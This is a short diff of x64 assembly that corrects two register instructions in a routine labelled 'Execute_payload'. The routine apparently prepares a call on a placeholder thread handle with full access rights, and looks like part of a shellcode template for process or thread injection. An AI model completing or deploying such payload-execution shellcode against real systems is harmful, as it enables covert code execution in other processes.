@@ -39,8 +39,8 @@ Execute_payload:
 	mov rcx, 4444444444444444h ; arg1 - received hThread
 	xor rdx, rdx ; arg2 
 	mov edx, 1FFFFFh 
-	mov r8, r8 ; ObjAtt =  NULL
-	xor r9, -1   ; arg4
+	xor r8, r8 ; ObjAtt =  NULL
+	mov r9, -1   ; arg4
 
 	push 0
 	push 0
